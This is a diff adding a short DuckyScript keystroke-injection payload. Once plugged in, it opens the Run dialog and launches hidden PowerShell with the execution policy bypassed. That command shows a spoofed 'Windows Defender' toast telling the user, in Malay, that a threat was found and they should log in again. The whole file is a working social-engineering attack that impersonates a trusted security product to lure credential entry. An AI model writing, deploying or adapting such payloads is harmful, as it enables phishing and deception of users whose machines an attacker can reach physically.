@@ -1,0 +1,14 @@
+DEFAULTDELAY 20
+DELAY 1800
+GUI r
+DELAY 700
+STRING powershell -w hidden -nop -ep bypass -c
+STRING  "[Windows.UI.Notifications.ToastNotificationManager,Windows.UI.Notifications,ContentType=Windo
+STRING wsRuntime]|Out-Null;$t=[Windows.UI.Notifications.ToastNotificationManager]::GetTemplateContent(
+STRING [Windows.UI.Notifications.ToastTemplateType]::ToastText02);$x=$t.GetElementsByTagName('text');$
+STRING x.Item(0).AppendChild($t.CreateTextNode('Windows
+STRING  Defender'))|Out-Null;$x.Item(1).AppendChild($t.CreateTextNode('Ancaman ditemui. Sila log masuk
+STRING  semula.'))|Out-Null;[Windows.UI.Notifications.ToastNotificationManager]::CreateToastNotifier('
+STRING Defender').Show((New-Object
+STRING  Windows.UI.Notifications.ToastNotification $t))"
+ENTER
